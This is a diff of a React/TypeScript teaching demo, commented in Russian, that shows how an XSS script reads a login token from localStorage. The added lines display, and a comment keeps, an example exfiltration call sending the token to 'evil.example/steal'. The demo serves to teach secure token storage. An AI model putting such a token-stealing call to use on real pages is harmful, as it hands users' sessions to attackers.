@@ -42,7 +42,8 @@ const TOKEN_PETR = 'demo-token-petr';
 // origin — и читает то же хранилище одной строкой:
 //   localStorage.getItem('demo15-token'); // 'demo-token-anna'
 // Решение: посмотреть, как это выглядит. Кнопка «Войти» кладёт токен,
-// кнопка «Выполнить код XSS» делает ровно то, что сделал бы чужой скрипт:
+// кнопка «Выполнить код XSS» делает ровно то, что сделал бы чужой
+// скрипт: читает хранилище и собирает адрес, куда отправит токен.
 function TokenTheft() {
   const [stored, setStored] = useState<string | null>(null);
   const [stolen, setStolen] = useState<string | null>(null);
@@ -86,6 +87,11 @@ function TokenTheft() {
           ? 'ничего — токена в хранилище нет'
           : `украдено «${stolen}»`}
       </p>
+      {stolen !== null && (
+        <p className="lab__message">
+          → отправит на: https://evil.example/steal?t={stolen}
+        </p>
+      )}
     </div>
   );
 }
@@ -94,7 +100,8 @@ function TokenTheft() {
 //     право читать есть у каждого скрипта, который выполнится на
 //     странице, — и у вашего, и у внедрённого;
 //   настоящий XSS не вернёт значение в консоль, а отправит его на чужой
-//     сервер: fetch('https://evil.example/steal?t=' + токен);
+//     сервер — адрес виден под «украдено»:
+//       fetch('https://evil.example/steal?t=' + токен);
 //   поэтому «положу токен в localStorage, но аккуратно» не работает:
 //     аккуратность кода не мешает чужому коду прочитать хранилище.
 // Запомнить: XSS + токен в JS-доступном месте = токен утёк.
